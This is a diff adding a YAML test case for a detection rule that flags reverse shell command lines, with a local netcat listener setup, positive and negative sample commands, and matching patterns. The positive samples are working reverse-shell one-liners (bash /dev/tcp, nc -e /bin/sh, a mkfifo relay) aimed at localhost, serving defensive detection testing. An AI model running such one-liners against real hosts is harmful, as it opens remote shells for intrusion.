@@ -1,0 +1,44 @@
+name: reverse-shell
+title: Reverse Shell Command Lines
+rule_title: Potential Reverse Shell Command Line
+description: Detects common reverse shell one-liners using /dev/tcp, netcat -e and a named pipe relay.
+mode: process
+image: alpine:3.20
+setup:
+- apk add -q strace bash
+prepare:
+- (while true; do nc -l -p 4444 >/dev/null 2>&1; done) &
+timeout: 15
+positive:
+- timeout -s KILL 3 bash -c 'bash -i >& /dev/tcp/127.0.0.1/4444 0>&1'
+- timeout -s KILL 3 nc 127.0.0.1 4444 -e /bin/sh
+- timeout -s KILL 3 sh -c 'rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | sh -i 2>&1 | nc 127.0.0.1 4444 > /tmp/f'
+negative:
+- timeout -s KILL 3 nc -z 127.0.0.1 4444
+- sh -c 'echo test | timeout -s KILL 3 nc 127.0.0.1 4444'
+- bash -c 'echo hi > /dev/null'
+detection:
+  selection_devtcp:
+    CommandLine|contains:
+    - /dev/tcp/
+    - /dev/udp/
+  selection_nc_exec:
+    Image|endswith:
+    - /nc
+    - /ncat
+    - /netcat
+    - /nc.traditional
+    CommandLine|re: \s-[ce]\s
+  selection_fifo:
+    CommandLine|contains|all:
+    - mkfifo
+    - 'nc '
+  condition: 1 of selection_*
+references:
+- https://github.com/redcanaryco/atomic-red-team/blob/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1059.004/T1059.004.md
+tags:
+- attack.execution
+- attack.t1059.004
+level: high
+falsepositives:
+- Administrators using netcat or bash network redirection for legitimate transfers
